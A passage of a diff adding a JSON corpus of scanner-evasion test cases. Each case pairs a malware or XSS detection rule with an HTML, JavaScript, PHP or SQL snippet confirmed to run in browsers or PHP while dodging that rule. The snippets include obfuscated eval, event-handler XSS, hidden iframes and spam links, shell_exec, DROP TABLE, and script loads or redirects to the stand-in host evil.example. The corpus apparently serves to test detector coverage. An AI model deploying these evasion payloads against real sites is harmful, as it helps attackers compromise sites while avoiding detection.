@@ -1,0 +1,1367 @@
+[
+ {
+  "id": "inline-comment",
+  "rule": "ishacked-inline-script",
+  "text": "<script><!--\n__hit()\n</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "obf-comment",
+  "rule": "deep-malware-cleaner-obfuscated-script",
+  "text": "<script><!--\neval(\"__hit()\")\n</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "skimmer-lt",
+  "rule": "pressfence-card-skimmer",
+  "text": "<script>if(1<2){var cc_number=1;__hit()}</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "inline-data-src",
+  "rule": "ishacked-inline-script",
+  "text": "<script data-src=\"x\">__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "inline-src-in-value",
+  "rule": "ishacked-inline-script",
+  "text": "<script id=\"a src=b\">__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "inline-data-type",
+  "rule": "ishacked-inline-script",
+  "text": "<script data-type=\"application/ld+json\">__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "onerror-unquoted",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<img src=x onerror=__hit()>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "onload-slash",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<svg/onload=\"__hit()\"></svg>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-uri-unquoted",
+  "rule": "guardian-gaze-javascript-uri-xss",
+  "text": "<a href=javascript:__hit()>x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "refresh-content-first",
+  "rule": "pressfence-meta-refresh",
+  "text": "<meta content=\"0;url=https://evil.example/\" http-equiv=\"refresh\">",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "refresh-no-url",
+  "rule": "pressfence-meta-refresh",
+  "text": "<meta http-equiv=\"refresh\" content=\"0;https://evil.example/\">",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "src-leading-space",
+  "rule": "ishacked-untrusted-script",
+  "text": "<script src=\" https://evil.example/x.js\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "src-backslashes",
+  "rule": "ishacked-untrusted-script",
+  "text": "<script src=\"https:\\\\evil.example/x.js\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "src-double-backslash",
+  "rule": "ishacked-untrusted-script",
+  "text": "<script src=\"\\\\evil.example/x.js\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "src-slash-backslash",
+  "rule": "ishacked-untrusted-script",
+  "text": "<script src=\"/\\evil.example/x.js\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "src-entity",
+  "rule": "ishacked-untrusted-script",
+  "text": "<script src=\"https&#58;//evil.example/x.js\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "src-tab",
+  "rule": "ishacked-untrusted-script",
+  "text": "<script src=\"ht\ttps://evil.example/x.js\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "src-scheme-backslash-slash",
+  "rule": "ishacked-untrusted-script",
+  "text": "<script src=\"https:\\/evil.example/x.js\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-entity",
+  "rule": "ishacked-untrusted-iframe",
+  "text": "<iframe src=\"https&#58;//evil.example/f\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-backslash",
+  "rule": "ishacked-untrusted-iframe",
+  "text": "<iframe src=\"https:\\\\evil.example/f\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-uri-entity",
+  "rule": "guardian-gaze-javascript-uri-xss",
+  "text": "<a href=\"javascript&#58;__hit()\">x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-uri-tab",
+  "rule": "guardian-gaze-javascript-uri-xss",
+  "text": "<a href=\"java\tscript:__hit()\">x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "data-script-entity",
+  "rule": "pressfence-data-uri-script",
+  "text": "<script src=\"data&#58;text/javascript,__hit()\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "data-script-tab",
+  "rule": "pressfence-data-uri-script",
+  "text": "<script src=\"da\tta:text/javascript,__hit()\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "refresh-entity",
+  "rule": "pressfence-meta-refresh",
+  "text": "<meta http-equiv=\"refresh\" content=\"0;url=https&#58;//evil.example/\">",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "redirect-backtick",
+  "rule": "pressfence-redirect",
+  "text": "<script>location=`https://evil.example/`</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "import-backtick",
+  "rule": "pressfence-remote-import",
+  "text": "<script>import(`https://evil.example/m.js`).catch(()=>{})</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "loader-backtick",
+  "rule": "pressfence-script-loader",
+  "text": "<script>var s=document.createElement(\"script\");s.src=`https://evil.example/x.js`;document.head.appendChild(s)</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "timer-backtick",
+  "rule": "pressfence-string-timer",
+  "text": "<script>setTimeout(`__hit();`)</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "constructor-backtick",
+  "rule": "pressfence-constructor-call",
+  "text": "<script>[][`constructor`][`constructor`](\"__hit()\")()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "assembled-backtick",
+  "rule": "pressfence-assembled-property-name",
+  "text": "<script>window.hitnow=__hit;window[`hit`+`now`]()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "hex-backtick",
+  "rule": "pressfence-hex-escaped-script",
+  "text": "<script>var a=[`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`,`\\x5f\\x5f`];__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-comment",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>eval/**/(\"__hit()\")</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-decoded-comment",
+  "rule": "deep-malware-cleaner-eval-decoded",
+  "text": "<script>eval(/**/atob(\"X19oaXQoKQ==\"))</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "atob-comment",
+  "rule": "ishacked-obfuscated-script",
+  "text": "<script>atob/**/(\"eA==\");__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "fromcharcode-space",
+  "rule": "ishacked-obfuscated-script",
+  "text": "<script>String . fromCharCode(65);__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "docwrite-comment",
+  "rule": "kvnbbg-document-write",
+  "text": "<script>document.write/**/(\"<b></b>\");__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "newfunction-comment",
+  "rule": "pressfence-new-function",
+  "text": "<script>new/**/Function(\"__hit()\")()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "websocket-comment",
+  "rule": "pressfence-websocket",
+  "text": "<script>try{new WebSocket/**/(\"wss://evil.example/\")}catch(e){};__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "constructor-comment",
+  "rule": "pressfence-constructor-call",
+  "text": "<script>[][\"constructor\"][\"constructor\"]/**/(\"__hit()\")()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "timer-comment",
+  "rule": "pressfence-string-timer",
+  "text": "<script>setTimeout/**/(\"__hit();\")</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-zero-unitless",
+  "rule": "guardian-gaze-hidden-iframe",
+  "text": "<iframe id=\"t\" src=\"about:blank\" style=\"width:0;height:0;border:0\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-css-comment",
+  "rule": "guardian-gaze-hidden-iframe",
+  "text": "<iframe id=\"t\" src=\"about:blank\" style=\"display:/**/none\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-css-comment-dmc",
+  "rule": "deep-malware-cleaner-hidden-iframe",
+  "text": "<iframe id=\"t\" src=\"about:blank\" style=\"display:/**/none\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-offscreen-em",
+  "rule": "pressfence-hidden-link",
+  "text": "<div id=\"t\" style=\"position:absolute;left:-999em\"><a href=\"https://spam.example/\">x</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-css-comment",
+  "rule": "pressfence-hidden-link",
+  "text": "<a id=\"t\" style=\"display:/**/none\" href=\"https://spam.example/\">x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "links-opacity-decimal",
+  "rule": "pressfence-links-hidden-by-size",
+  "text": "<div id=\"t\" style=\"opacity:0.0\"><a href=\"https://spam.example/\">x</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "unicode-braces",
+  "rule": "pressfence-unicode-escaped-letters",
+  "text": "<script>window.hitnow=__hit;window[\"\\u{68}\\u{69}\\u{74}\\u{6e}\\u{6f}\\u{77}\"]()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-escaped-backslashes",
+  "rule": "pressfence-redirect",
+  "text": "<script>location='\\\\\\\\evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-leading-space",
+  "rule": "pressfence-redirect",
+  "text": "<script>location=' //evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-leading-tab-escape",
+  "rule": "pressfence-redirect",
+  "text": "<script>location='\\thttps://evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-tab-escape-in-scheme",
+  "rule": "pressfence-redirect",
+  "text": "<script>location='ht\\ttps://evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-line-continuation",
+  "rule": "pressfence-redirect",
+  "text": "<script>location='ht\\\ntps://evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-scheme-without-slashes",
+  "rule": "pressfence-redirect",
+  "text": "<script>location='http:evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-scheme-backslashes",
+  "rule": "pressfence-redirect",
+  "text": "<script>location='https:\\\\\\\\evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-import-slash-backslash",
+  "rule": "pressfence-remote-import",
+  "text": "<script>import('/\\\\evil.example/m.js').catch(()=>{})</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-loader-tab-escape",
+  "rule": "pressfence-script-loader",
+  "text": "<script>var s=document.createElement('script');s.src='\\t//evil.example/x.js';document.head.appendChild(s)</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-loader-tab-in-scheme",
+  "rule": "pressfence-script-loader",
+  "text": "<script>var s=document.createElement('script');s.src='h\\ttps://evil.example/x.js';document.head.appendChild(s)</script>",
+  "confirmed_in": [
+   "Chromium"
+  ]
+ },
+ {
+  "id": "js-loader-backtick-tag",
+  "rule": "pressfence-script-loader",
+  "text": "<script>var s=document.createElement(`script`);s.src='https://evil.example/x.js';document.head.appendChild(s)</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-line-comment",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>eval//x\n(\"__hit()\")</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-html-open-comment",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>eval<!--x\n(\"__hit()\")</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-html-close-comment",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>eval\n-->x\n(\"__hit()\")</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-byte-order-mark",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>eval﻿(\"__hit()\")</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-line-separator",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>eval (\"__hit()\")</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-line-comment-ended-by-line-separator",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>eval//x (\"__hit()\")</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-new-line-comment",
+  "rule": "pressfence-new-function",
+  "text": "<script>new//x\nFunction(\"__hit()\")()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "php-eval-comment",
+  "rule": "ishacked-php-or-encoded-code",
+  "text": "eval/**/(base64_decode(\"ZWNobyAiUkFOXG4iOw==\"));",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-eval-comment-inside",
+  "rule": "ishacked-php-or-encoded-code",
+  "text": "eval(/**/base64_decode(\"ZWNobyAiUkFOXG4iOw==\"));",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-gzinflate-comment",
+  "rule": "guardian-gaze-compressed-payload",
+  "text": "eval(gzinflate/**/(gzdeflate(\"echo \\\"RAN\\n\\\";\")));",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-base64-decode-comment",
+  "rule": "exploit-scanner-base64-decode",
+  "text": "echo base64_decode/**/(\"UkFOCg==\");",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-rawurldecode-comment",
+  "rule": "kvnbbg-obfuscated-php-chain",
+  "text": "echo rawurldecode/**/(\"RAN%0A\");",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-shell-exec-comment",
+  "rule": "kvnbbg-dangerous-exec",
+  "text": "echo shell_exec/**/(\"echo RAN\");",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-shell-exec-user-input-comment",
+  "rule": "guardian-gaze-shell-command-user-input",
+  "text": "$_GET[\"c\"]=\"echo RAN\"; echo shell_exec(/**/$_GET[\"c\"]);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-file-get-contents-comment",
+  "rule": "kvnbbg-remote-code-loader",
+  "text": "echo file_get_contents/**/(\"https://evil.example/x\");",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-shell-exec-hash-comment",
+  "rule": "kvnbbg-dangerous-exec",
+  "text": "echo shell_exec # c\n(\"echo RAN\");",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-shell-exec-line-comment",
+  "rule": "kvnbbg-dangerous-exec",
+  "text": "echo shell_exec // c\n(\"echo RAN\");",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-wpdb-arrow-spaced",
+  "rule": "exploit-scanner-drop-table",
+  "text": "$wpdb -> query(\"DROP TABLE x\");",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "sql-block-comment",
+  "rule": "exploit-scanner-drop-table",
+  "text": "$wpdb->query(\"DROP/**/TABLE x\");",
+  "confirmed_in": [
+   "MySQL 8.0"
+  ]
+ },
+ {
+  "id": "sql-dash-comment",
+  "rule": "exploit-scanner-drop-table",
+  "text": "$wpdb->query(\"DROP -- c\nTABLE x\");",
+  "confirmed_in": [
+   "MySQL 8.0"
+  ]
+ },
+ {
+  "id": "sql-hash-comment",
+  "rule": "exploit-scanner-drop-table",
+  "text": "$wpdb->query(\"DROP # c\nTABLE x\");",
+  "confirmed_in": [
+   "MySQL 8.0"
+  ]
+ },
+ {
+  "id": "quoted-gt-before-src",
+  "rule": "ishacked-untrusted-script",
+  "text": "<script title=\"a>b\" src=\"https://evil.example/x.js\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "quoted-gt-iframe",
+  "rule": "ishacked-untrusted-iframe",
+  "text": "<iframe title=\"a>b\" src=\"https://evil.example/f\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "other-quote-in-style",
+  "rule": "pressfence-hidden-link",
+  "text": "<a id=\"t\" style=\"font-family:'x';display:none\" href=\"https://spam.example/\">x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "unquoted-style",
+  "rule": "pressfence-hidden-link",
+  "text": "<a id=\"t\" style=display:none href=\"https://spam.example/\">x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "css-escape",
+  "rule": "pressfence-hidden-link",
+  "text": "<a id=\"t\" style=\"displ\\61 y:none\" href=\"https://spam.example/\">x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-hex-escape-slashes",
+  "rule": "pressfence-redirect",
+  "text": "<script>location='\\x2f\\x2fevil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-unicode-escape-scheme",
+  "rule": "pressfence-redirect",
+  "text": "<script>location='\\u0068ttps://evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "loader-exception-subdomain",
+  "rule": "kvnbbg-remote-code-loader",
+  "text": "file_get_contents('https://api.wordpress.org.evil.example/x');",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "loader-exception-query",
+  "rule": "kvnbbg-remote-code-loader",
+  "text": "file_get_contents('https://evil.example/x?api.wordpress.org');",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "wp-embed-copied",
+  "rule": "ishacked-untrusted-iframe",
+  "text": "<iframe class=\"wp-embedded-content\" sandbox=\"allow-scripts\" security=\"restricted\" src=\"https://evil.example/p/embed/#?secret=a\" data-secret=\"a\" width=\"1\" height=\"1\" style=\"position:absolute;clip:rect(1px,1px,1px,1px)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "hidden-container-display-none",
+  "rule": "pressfence-hidden-link",
+  "text": "<div id=\"t\" style=\"display:none\"><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "hidden-container-visibility",
+  "rule": "pressfence-hidden-link",
+  "text": "<div id=\"t\" style=\"visibility:hidden\"><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "links-height-overflow-y",
+  "rule": "pressfence-links-hidden-by-size",
+  "text": "<div id=\"t\" style=\"height:0;overflow-y:hidden\"><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "links-height-overflow-clip",
+  "rule": "pressfence-links-hidden-by-size",
+  "text": "<div id=\"t\" style=\"height:0;overflow:clip\"><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "links-width-zero",
+  "rule": "pressfence-links-hidden-by-size",
+  "text": "<div id=\"t\" style=\"width:0;overflow:hidden\"><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "event-ontoggle",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<details open ontoggle=\"__hit()\"><summary>x</summary></details>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "event-onfocus-autofocus",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<input autofocus onfocus=\"__hit()\">",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "event-onanimationstart",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<style>@keyframes k{}</style><b style=\"animation:k 1s\" onanimationstart=\"__hit()\">x</b>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "event-onpageshow",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<svg onpageshow=\"__hit()\"></svg><body onpageshow=\"__hit()\">",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ev-quote-early",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<img src=x onerror=\"$('body');__hit()\">",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ev-quote-first",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<img src=x onerror=\"'',__hit()\">",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ev-no-space",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<img src=\"x\"onerror=\"__hit()\">",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ev-stylesheet-tail",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<link rel=preload as=style href=/s.css onload=\"this.rel='stylesheet';'';__hit()\">",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-void-space",
+  "rule": "guardian-gaze-javascript-uri-xss",
+  "text": "<a href=\"javascript:void(0) ;__hit()\">x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-void-comment",
+  "rule": "guardian-gaze-javascript-uri-xss",
+  "text": "<a href=\"javascript:void(0)//%0a__hit()\">x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-void-quote",
+  "rule": "guardian-gaze-javascript-uri-xss",
+  "text": "<a href='javascript:void(0);\"\";__hit()'>x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-semicolon-quote",
+  "rule": "guardian-gaze-javascript-uri-xss",
+  "text": "<a href='javascript:;\"\";__hit()'>x</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-dot0",
+  "rule": "guardian-gaze-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:.0px;height:.0px\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-exp",
+  "rule": "guardian-gaze-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:0e0px;height:0e0px\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-plus",
+  "rule": "guardian-gaze-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:+0px;height:+0px\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-subpixel",
+  "rule": "guardian-gaze-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:0.5px;height:0.5px\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-calc",
+  "rule": "pressfence-iframe-css-function",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:calc(0px);height:calc(0px)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "embed-data-src",
+  "rule": "ishacked-untrusted-iframe",
+  "text": "<iframe class=\"wp-embedded-content\" sandbox=\"allow-scripts\" security=\"restricted\" data-src=\"https://test.example/p/embed/#?secret=a\" src=\"https://evil.example/p/embed/#?secret=a\" data-secret=\"a\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "embed-second-src",
+  "rule": "ishacked-untrusted-iframe",
+  "text": "<iframe class=\"wp-embedded-content\" sandbox=\"allow-scripts\" security=\"restricted\" src=\"https://evil.example/p/embed/#?secret=a\" src=\"https://test.example/p/embed/#?secret=a\" data-secret=\"a\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "embed-in-title",
+  "rule": "ishacked-untrusted-iframe",
+  "text": "<iframe title=\"src='https://test.example/#?secret=a'\" class=\"wp-embedded-content\" sandbox=\"allow-scripts\" security=\"restricted\" src=\"https://evil.example/p/\" data-secret=\"a\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "srcdoc",
+  "rule": "ishacked-inline-script",
+  "text": "<iframe srcdoc=\"&lt;script&gt;parent.__hit()&lt;/script&gt;\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-minus",
+  "rule": "guardian-gaze-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:-0px;height:-0px\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
